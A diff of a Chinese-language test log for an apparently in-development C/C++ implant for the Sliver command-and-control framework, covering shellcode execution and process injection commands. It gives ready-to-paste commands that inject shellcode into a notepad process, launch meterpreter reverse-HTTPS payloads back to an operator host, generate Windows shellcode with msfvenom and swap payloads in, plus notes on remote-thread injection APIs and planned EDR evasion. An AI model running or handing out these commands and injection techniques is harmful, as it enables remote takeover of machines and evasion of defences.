@@ -3397,113 +3397,95 @@ wasm ls
 
 ---
 
-## 57. `execute-shellcode` / `msf` / `msf-inject`（TaskReq 的 LocalTask/RemoteTask 对齐）（2026-12-19，待验收）
+## 57. execute-shellcode / msf / msf-inject（2026-12-19；Windows/Linux 大部分 PASS，剩 3 条待补）
 
-### 57.1 官方语义（Go 植入体 taskHandler，handlers_windows.go:187 / handlers_linux.go:159）
+### 57.1 状态速览
 
-```go
-if task.Pid == 0 { err = taskrunner.LocalTask(task.Data, task.RWXPages) }
-else             { err = taskrunner.RemoteTask(int(task.Pid), task.Data, task.RWXPages) }
-resp([]byte{}, err)
+| 项 | Windows | Linux |
+|---|---|---|
+| `execute-shellcode <file>`（Pid=0，本地执行） | **PASS**（INTEGRAL_STRAP @8da913e4） | **PASS**（CHILLY_READ @8da913e4，`/tmp/sliver_task_ok`=`ok`） |
+| `execute-shellcode -r <file>`（RWX 页） | **PASS** | 未单测（`rwx_pages` 在 POSIX 被忽略、统一 `mprotect` RX，与 Go 一致） |
+| `execute-shellcode --pid <pid> <file>` | **PASS**（注入 notepad PID 4292，输出 `Executed shellcode on target`） | 待测（S2：应 no-op 成功） |
+| `msf --payload … --lhost … --lport …`（Pid=0） | **PASS**（Task 成功；控制台显示 `Failed to inject payload:` 空错误，见 57.3） | **PASS**（同左） |
+| `msf-inject --pid <pid> …` | 待测（S1：上次缺 `--lhost`，client 直接报 `Invalid lhost ''`） | 待测（S3：应 no-op 成功） |
+
+已通过的原始输出（2026-12-19）：
+
+- Windows `INTEGRAL_STRAP`（@8da913e4）：`execute-shellcode …shellcode-ret.bin` → `[*] Executed shellcode on target`；`execute-shellcode -r …shellcode-ret.bin` → 同；
+  `execute-shellcode --pid 4292 …w64_notepad.bin` → 同（`ps -f` 显示 notepad.exe=4292）。
+- Linux `CHILLY_READ`（@8da913e4）：`execute-shellcode …shellcode-linux-x64-writefile.bin` → `[*] Executed shellcode on target`；
+  `ls /tmp` 出现 `sliver_task_ok`（3 B），`cat /tmp/sliver_task_ok` → `ok`。
+- 两平台：`msf --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444` → `[!] Failed to inject payload:`（空）= 成功（见 57.3）。
+
+### 57.2 还需要补的 3 条（逐条照抄；都在 console 的会话提示符下输入）
+
+规则：**测试文件都在操作者本机**（console 这台 Windows），不用拷到目标 VM；`<PID>` 换成 `ps` 里查到的进程号。
+
+**S1 · Windows：`msf-inject`（必须带 `--lhost`/`--lport`/`--payload`）**
+
+```text
+ps -f
 ```
 
-- `LocalTask`（Pid=0）：Windows = 分配 RW（`RWXPages=true` 则 RWX）→ 拷贝 → 非 RWX 时 `VirtualProtect` 成 RX → `CreateThread(addr)`；
-  Linux/Darwin = fork/clone 子进程（关 ≥3 的 fd，页 `mprotect` 成 RX）→ 调用 shellcode → 父进程 `wait`，**被信号杀死或非零退出码算失败**。
-- `RemoteTask`（Pid≠0）：Windows = 注入目标进程（OpenProcess/DuplicateHandle/injectTask）；**Linux/Darwin 直接 `return nil`（no-op 成功）**。
-- `Encoder` 字段官方不参与执行（服务端 msf 路径发 `"raw"`、`execute-shellcode` 不发该字段）。
+找 `notepad.exe` 的 Pid（示例里是 4292），然后：
 
-### 57.2 本轮 C 植入体改动（子模块 `8da913e`）
+```text
+msf-inject --pid 4292 --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444
+```
 
-| 项 | 之前 | 现在 |
-|---|---|---|
-| `Pid == 0`（`execute-shellcode` 不带 `--pid`、`msf`） | `handle_task` 要求 `Pid and Data are required` → 直接报错 | 走 `sliver_local_shellcode()`：Win `VirtualAlloc`(RW/RWX)→拷贝→(非 rwx) `VirtualProtect` RX→`CreateThread`；POSIX `mmap` RW→拷贝→`mprotect` RX→`fork` 子进程（关 fd≥3）→调用→`_exit(0)`，父 `waitpid`，信号/非零退出=失败（与 Go LocalTask 一致） |
-| `Pid != 0` 在 Linux | `sliver_inject_shellcode` 返回 -1 → 报 `injection into pid N failed` | 返回 0 no-op（与 Go Linux `RemoteTask return nil` 一致） |
-| `Pid != 0` 在 Windows | OpenProcess/VirtualAllocEx/WriteProcessMemory/(VirtualProtectEx)/CreateRemoteThread | 不变（原有实现与 Go 行为等价） |
-| `Encoder="gzip"` | 解压后执行 | 保留（服务端实际发 `raw`，不影响） |
-| 测试 | 无 | `tests/unit/test_local_shellcode.c`：`ret`(C3) 必须成功；POSIX `ud2`(0F 0B) 必须失败。WSL gate-ON ctest **19 项 18 通过**（旧 `config_self_check` 失败不计）；MinGW/MSVC gate-ON/OFF 构建通过 |
+期望控制台：`[!] Failed to inject payload:`（后面没有错误文本）= Task 成功（上游打印反转，见 57.3）。
+*上次你输入的是 `msf-inject --pid 4292`，缺 `--lhost` → client 在发请求前报 `Invalid lhost '', see help msf-inject`，不是植入体问题。*
 
-夹具（仓库内，`implant-cpp/tests/fixtures/`）：
-- `shellcode-ret.bin`：1 字节 `C3`（ret），两平台通用，最小成功用例；
-- `shellcode-linux-x64-writefile.bin`（94 字节，源码 `.s` 同目录）：Linux x64，写 `/tmp/sliver_task_ok`（内容 `ok
-`）后 `exit(0)`，用于看得到效果；
-- Windows 可见效果的 shellcode 可用 Kali 上的 msfvenom 生成：`msfvenom -p windows/x64/exec CMD=notepad.exe -f raw -o w64_notepad.bin`（再拷到操作者本机）。
+可选可见效果（本机 PowerShell，把 msfvenom 替身的输出换成弹 notepad 的 shellcode）：
 
-### 57.3 验收步骤（先重新 generate-cpp：Windows mingw + Linux zig，本机运行 server 无需重编）
+```powershell
+Copy-Item D:\GOPATH\src\C2\sliver\output\w64_notepad.bin D:\GOPATH\src\C2\sliver\output\msfshim\payload.bin -Force
+```
 
-**A. `execute-shellcode` —— 本地执行（Pid=0）**
+然后再跑 `msf-inject …`（或 `msf --lhost … --lport …`）：VM 上应弹出 notepad 窗口（注入成功）；测完可把 `payload.bin` 还原为 1 字节 `C3`。
 
-1. Windows 会话：
-   ```text
-   execute-shellcode D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-ret.bin
-   ```
-   期望：`[*] Executed shellcode on target`（`PrintExecuteShellcode`：无 error 时打印这一句）；会话保持，`ping` 正常。
-2. Windows `--rwx-pages`：
-   ```text
-   execute-shellcode -r D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-ret.bin
-   ```
-   期望同上（RWX 分配路径）。
-3. Windows 可见效果（可选；用 Kali 生成 `w64_notepad.bin` 拷到 `D:/GOPATH/src/C2/sliver/output/w64_notepad.bin`）：
-   ```text
-   execute-shellcode D:/GOPATH/src/C2/sliver/output/w64_notepad.bin
-   ```
-   期望：弹出 notepad（LocalTask 在植入体内新线程运行）。
-4. Linux 会话：
-   ```text
-   execute-shellcode D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-linux-x64-writefile.bin
-   ```
-   期望：`[*] Executed shellcode on target`；再
-   ```text
-   ls /tmp
-   ```
-   应看到 `sliver_task_ok`；`cat /tmp/sliver_task_ok` → `ok`（或 `download` 取回看内容）。
-5. Linux `Pid != 0`（与 Go 的 no-op 对齐）：
-   ```text
-   execute-shellcode --pid 1 D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-ret.bin
-   ```
-   期望：`[*] Executed shellcode on target`（Linux RemoteTask 不注入，返回成功）。
-6. 错误分支（可选）：Windows 上 `execute-shellcode --pid 4 D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-ret.bin`
-   期望：`task: injection into pid 4 failed`（OpenProcess 拒绝）。
+**S2 · Linux：`execute-shellcode --pid`（Go 在 Linux 是 no-op）**
 
-**B. `execute-shellcode` —— Windows 远程注入（Pid ≠ 0）**
+```text
+execute-shellcode --pid 1 D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-ret.bin
+```
 
-1. `ps` 找 notepad（或任一同用户进程）的 PID；
-2. ```text
-   execute-shellcode --pid <PID> D:/GOPATH/src/C2/sliver/output/w64_notepad.bin
-   ```
-   期望：`[*] Executed shellcode on target`；目标进程里执行了 shellcode（notepad 弹窗）。
+期望：`[*] Executed shellcode on target`；`/tmp/sliver_task_ok` 不会变化（官方 Go 的 Linux `RemoteTask` 直接返回成功、不注入）。
 
-**C. `msf` / `msf-inject`（服务端需要 `msfvenom` 在 PATH）**
+**S3 · Linux：`msf-inject`（no-op）**
 
-服务端 `server/rpc/rpc-msf.go`：`Msf` → `msf.VenomPayload(...)`（跑 `msfvenom --platform … --arch … --format raw --payload … LHOST= LPORT= EXITFUNC=thread`，取 stdout）→
-`TaskReq{Encoder:"raw", Data, RWXPages:true, Pid:0}`；`MsfRemote` 同但带 `Pid`。
+```text
+msf-inject --pid 1 --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444
+```
 
-- **有 msfvenom**（Metasploit 主机）：Windows 会话
-  ```text
-  msf --payload meterpreter_reverse_https --lhost 192.168.109.1 --lport 4444
-  ```
-  期望：植入体本地执行（Pid=0、RWX），msf 监听端收到回连（或按所选 payload 的效果）。
-  `msf-inject --pid <PID> --payload … --lhost … --lport …` → 注入目标进程。
-- **无 msfvenom（本机现状）**：用替身 `D:/GOPATH/src/C2/sliver/output/msfshim/msfvenom.exe`（把旁边 `payload.bin` 的字节原样打到 stdout，
-  默认是 1 字节 `C3`，可替换为任意真实 shellcode）。启动 server 前把该目录放进 PATH：
-  ```powershell
-  $env:PATH = "D:\GOPATH\src\C2\sliver\output\msfshim;" + $env:PATH
-  .\sliver-server-wasm2.exe
-  ```
-  然后 `msf --lhost 192.168.109.1 --lport 4444` 即可跑通 Sliver 的 msf 流程（生成→TaskReq→植入体 LocalTask）。
-  替身只验证 Sliver/植入体链路；真实 msfvenom 下唯一差别是 payload 字节。
-- **注意上游 console 打印 bug**：`client/command/exec/msf.go` 的 `PrintMsfRemote` 判反了——
-  成功（`Response.Err == ""`）时打印 `Failed to inject payload: `（空错误），失败（`Err != ""`）时打印 `Executed payload on target`。
-  这是官方 client 代码原样，验收以**植入体侧效果**为准（例如用可见效果的 shellcode；msf 回连可抓）。`execute-shellcode` 的打印是对的。
-- Linux `msf-inject --pid N` → TaskReq Pid=N → POSIX RemoteTask no-op 成功（同 Go）。
+期望：`[!] Failed to inject payload:`（空 = 成功；Linux 不注入是官方行为）。
 
-### 57.4 判据
+### 57.3 判读规则（避免误判）
 
-- A1/A2/A4/A5：控制台输出 `Executed shellcode on target`，会话不掉线；A4 在 Kali 上能看到 `/tmp/sliver_task_ok` = `ok`。
-- B：`Executed shellcode on target` 且目标进程执行了 shellcode。
-- C：有 msfvenom 时按 payload 效果（回连/弹窗）；替身时 `msf` 返回成功（植入体执行了 `payload.bin`）。
+- `execute-shellcode`：`[*] Executed shellcode on target` = 成功；`task: …` / `rpc error …` = 失败。
+- **`msf` / `msf-inject` 的打印是反的**（上游 client 代码 `client/command/exec/msf.go` 的 `PrintMsfRemote`）：
+  成功（`Task.Response.Err == ""`）→ 打印 `[!] Failed to inject payload: `（空错误）；
+  失败（Err 非空）→ 打印 `Executed payload on target`。**判定成功看「错误为空 / 目标侧效果」，不要把 `Failed to inject payload:` 当成失败。**
+- `Invalid lhost ''` / `Invalid pid '-1'` = client 参数校验，未发 RPC（补 `--lhost` / `--pid` 重试即可）。
+- `msf` 需要 server 主机 PATH 有 `msfvenom`；本机没有时用替身 `D:\GOPATH\src\C2\sliver\output\msfshim\msfvenom.exe`（把同目录 `payload.bin` 原样写 stdout）。
+  如果 `msf` 报 `msfvenom not found in PATH`，在**启动 server 的终端**里先加 PATH 再启动：
 
-### 57.5 已知限制
+```powershell
+$env:PATH = "D:\GOPATH\src\C2\sliver\output\msfshim;" + $env:PATH
+.\sliver-server-wasm2.exe
+```
 
-- `execute-shellcode --interactive`（把 shellcode 注入新起的宿主进程并交互）沿用既有 `Shell` + `TaskReq{Pid}` 路径（Windows 无 PTY、依赖既有 shell/tunnel）；
-  未列入本次必测；需要时单列。
-- Windows LocalTask 未做 Go 版的 `refresh()`（ntdll 重映射/EDR 规避），属免杀阶段工作。
+  当前这轮 `msf` 已返回 Task 成功，说明 server 已能调到 msfvenom（替身或真实），无需重开。
+
+### 57.4 夹具（都在本机，直接抄路径）
+
+- `D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-ret.bin`（1 B，`C3`，最小成功用例，两平台通用）
+- `D:/GOPATH/src/C2/sliver/implant-cpp/tests/fixtures/shellcode-linux-x64-writefile.bin`（94 B，写 `/tmp/sliver_task_ok` 后退出）
+- `D:/GOPATH/src/C2/sliver/output/w64_notepad.bin`（279 B，Kali msfvenom 生成：`windows/x64/exec CMD=notepad.exe`）
+- 不在本轮必测：`execute-shellcode --interactive`（依赖 shell/PTY + tunnel）、`-S`（shikata-ga-nai 由 server 编码）、PE 输入（Donut 由 server 转 shellcode）——都属 server 侧能力，与植入体 TaskReq 无关。
+
+### 57.5 改动摘要（子模块 `8da913e`）
+
+- `TaskReq.Pid == 0` → `sliver_local_shellcode()`：Windows `VirtualAlloc`(RW/RWX)→拷贝→非 rwx 改 RX→`CreateThread`；POSIX `mmap`→`mprotect` RX→`fork` 子进程（关 fd≥3）→调用→`_exit(0)`，父 `waitpid`，信号/非零退出=失败。
+- `Pid != 0`：Windows 远程注入（原有 OpenProcess/VirtualAllocEx/WriteProcessMemory/(VirtualProtectEx)/CreateRemoteThread）；POSIX `sliver_inject_shellcode` 改为返回 0 no-op（对齐 Go Linux/Darwin `RemoteTask return nil`）。
+- 单测 `tests/unit/test_local_shellcode.c`（ret 成功、ud2 失败）；WSL gate-ON ctest 19 项 / 18 通过（旧 `config_self_check`）；MinGW/MSVC gate-ON/OFF 构建通过。
